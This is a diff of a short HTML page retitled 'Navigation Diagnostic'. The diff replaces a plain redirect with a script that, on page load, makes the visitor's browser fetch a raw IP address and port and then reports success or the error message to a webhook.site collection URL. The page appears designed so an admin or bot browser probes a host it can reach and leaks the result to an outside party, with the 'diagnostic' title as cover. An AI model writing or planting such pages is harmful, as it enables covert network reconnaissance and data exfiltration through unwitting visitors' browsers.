@@ -1,16 +1,29 @@
+
 <!DOCTYPE html>
 <html>
 <head>
   <meta charset="UTF-8">
-  <title>Admin Navigation Test</title>
+  <title>Navigation Diagnostic</title>
 </head>
 <body>
-  <h1>Navigation test</h1>
+  <h1>Navigation Diagnostic</h1>
 
   <script>
+    const webhook =
+      "https://webhook.site/2307f77b-badb-46f5-80af-e2cc36db2a62";
+
     const target = "http://70.153.139.28:6712/";
 
-    window.location.href = target;
+    fetch(target, { mode: "no-cors", redirect: "manual" })
+      .then(response => {
+        return fetch(webhook + "?probe=target-fetch-resolved");
+      })
+      .catch(error => {
+        return fetch(
+          webhook + "?probe=target-fetch-error-2&reason=" +
+          encodeURIComponent(error.message)
+        );
+      });
   </script>
 </body>
 </html>
